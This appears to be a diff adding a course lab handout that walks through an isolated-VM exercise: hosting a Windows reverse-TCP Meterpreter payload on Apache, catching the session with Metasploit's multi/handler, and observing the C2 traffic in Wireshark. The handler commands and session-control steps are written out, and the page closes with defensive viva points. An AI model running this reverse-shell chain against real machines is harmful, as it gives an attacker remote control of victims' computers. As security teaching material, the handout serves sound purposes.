@@ -1,0 +1,50 @@
+Experiment 4 — Metasploit reverse-TCP Meterpreter
+
+
+
+Goal: Generate a Windows reverse-TCP Meterpreter payload on Kali, deliver it to a Windows target over an isolated network, catch the session with multi/handler, and watch the C2 traffic in Wireshark.
+
+> Run this only on your own isolated lab VMs (here: Kali attacker 10.0.2.7, Windows XP target 10.0.2.15, both on the same NAT Network). It never touches a real machine.
+
+Why a reverse payload
+
+The target connects back to the attacker instead of the attacker connecting in. That traverses NAT and client-side firewalls, which usually block inbound but allow outbound. LHOST = attacker’s listening IP, LPORT = its port (here 5555).
+
+Steps
+
+1. Confirm the lab network. Both VMs on the same NAT Network. On Kali ifconfig → note eth0 = 10.0.2.7. On Windows ipconfig → 10.0.2.15, then ping 10.0.2.7.
+2. Generate the payload (msfvenom), targeting your LHOST/LPORT, output payload.exe. Confirm it: file payload.exe → PE32 executable.
+3. Host it so the target can fetch it:
+
+   sudo systemctl start apache2
+   mv payload.exe /var/www/html/
+
+   From Windows, browse http://10.0.2.7/ — the Apache page confirms reachability.
+4. Start the handler on Kali:
+
+   msfconsole
+   use multi/handler
+   set payload windows/meterpreter/reverse_tcp
+   set LHOST 10.0.2.7
+   set LPORT 5555
+   set ExitOnSession false
+   exploit -j          # runs as a background job
+5. Execute on target: browse http://10.0.2.7/payload.exe and run it.
+6. Catch the session: the handler reports the stage sent and a session opens from 10.0.2.15.
+
+   sessions
+   sessions -i 1
+7. Prove remote control in the Meterpreter prompt: dir, mkdir 1, dir.
+8. Observe C2: in Wireshark capture eth0, follow the TCP stream between the two IPs on port 5555.
+
+Fixes
+
+- No session opens: LHOST/LPORT in the payload must match the handler exactly; check the target can reach 10.0.2.7; confirm no host firewall ate the outbound 5555.
+- Payload won’t run on XP: make sure it’s a windows/... (32-bit) payload, not x64.
+- Apache page loads but download 404s: the file must be in /var/www/html/ and Apache running.
+
+Viva points
+
+- Meterpreter is an in-memory payload — interactive shell, file/process access, screenshots — with a small disk footprint.
+- This is the full client-side exploitation chain: generate → deliver (web/social) → execute → reverse connect → control.
+- Defences: don’t run untrusted executables; patch; egress-filter unexpected outbound connections; monitor for anomalous C2 traffic.
